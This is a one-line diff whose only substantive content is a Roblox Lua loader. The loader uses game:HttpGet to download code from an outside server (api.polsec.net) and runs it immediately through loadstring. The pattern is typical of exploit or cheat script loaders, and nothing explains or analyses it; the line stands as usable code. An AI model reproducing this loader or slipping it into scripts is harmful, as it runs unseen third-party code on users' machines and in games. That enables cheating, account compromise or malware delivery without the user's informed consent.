@@ -1,2 +1,1 @@
-
 loadstring(game:HttpGet("https://api.polsec.net/loader/60de00b1af75282f/0e9bf124728aa3bf", true))()
